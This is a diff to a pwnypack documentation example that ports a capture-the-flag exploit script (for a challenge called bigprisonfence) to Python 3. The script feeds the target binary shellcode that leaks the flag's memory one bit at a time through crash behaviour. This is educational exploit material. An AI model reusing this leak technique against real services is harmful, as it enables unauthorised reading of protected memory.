@@ -3,6 +3,8 @@ This example demonstrates how to use *pwnypack* to capture the flag of the Vanco
 ```python
 #! /usr/bin/env python
 
+from __future__ import print_function
+
 from pwny import *
 target.arch = Architecture.x86
 
@@ -14,8 +16,8 @@ def leak_byte(offset):
             f = Flow.execute('./bigpf')
             # f = Flow.connect_tcp('bigprisonfence.termsec.net', 49782)
 
-            f.until('NAME PROGRAM\n')
-            f.writeline('A' * 32)
+            f.until(b'NAME PROGRAM\n')
+            f.writeline(b'A' * 32)
             line = f.readline().strip()
             if len(line) != 45:
                 # address contained a nul byte, retry.
@@ -32,11 +34,11 @@ def leak_byte(offset):
                 int   0x80
             ''' % (flag_addr + offset, 1 << bit))
 
-            f.until('LOAD PROGRAM\n')
+            f.until(b'LOAD PROGRAM\n')
             f.write(P32(len(program)) + program, echo=False)
 
             try:
-                f.until('THANK YOU\n')
+                f.until(b'THANK YOU\n')
                 v |= 1 << bit
             except EOFError:
                 pass
@@ -54,5 +56,5 @@ while c != '\0':
     c = leak_byte(o)
     o += 1
 
-print 'Here is the flag:', flag
+print('Here is the flag:', flag)
 ```
